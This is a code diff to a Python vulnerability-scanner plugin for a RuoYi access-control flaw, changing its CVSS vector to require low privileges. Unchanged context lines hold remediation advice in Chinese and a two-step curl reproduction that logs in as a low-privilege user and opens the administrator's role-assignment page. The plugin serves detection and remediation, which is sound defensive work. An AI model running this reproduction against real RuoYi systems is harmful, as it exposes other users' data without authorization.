@@ -38,7 +38,7 @@ class Cve202546175AuthRoleScopePlugin(PluginBase):
     fix_detail = "【升级方案】升级 RuoYi 至包含 fix commit f935b2782f4237cdbcc13bdce76703e82c42f4fe 的版本\n【代码修复】SysUserController.authRole(GET) 在查询用户前调用 userService.checkUserDataScope(userId);\n【配置加固】收窄普通角色的数据范围（sys_role.data_scope），仅授予必需部门\n【WAF 规则】对 /system/user/authRole/ 路径的 userId 访问做越权审计与告警\n【合规】等保2.0 8.1.3 访问控制；OWASP A01:2021 失效的访问控制"
     reproduce = "# 1. 用数据范围受限的普通低权账号登录，取会话（authRole GET 无 @RequiresPermissions，仅需登录态）\ncurl -c c.txt -X POST 'http://target/login' -H 'Content-Type: application/json' -d '{\"username\":\"lowpriv\",\"password\":\"***\"}'\n# 2. 请求不可见用户（示例 userId=1 为超管）的角色分配页\ncurl -b c.txt -i 'http://target/system/user/authRole/1'\n# 预期（漏洞版）：页面渲染出目标用户登录名（admin）与角色分配表单\n# 预期（修复版）：页面提示「没有权限访问用户数据」"
     affected_versions = "<=4.8.0"
-    cvss_vector = "CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N"
+    cvss_vector = "CVSS:3.1/AV:N/AC:L/PR:L/UI:N/S:U/C:H/I:N/A:N"
     compliance = "等保2.0:8.1.3;OWASP:A01:2021"
     vuln_type = "auth"
     requires_auth = False
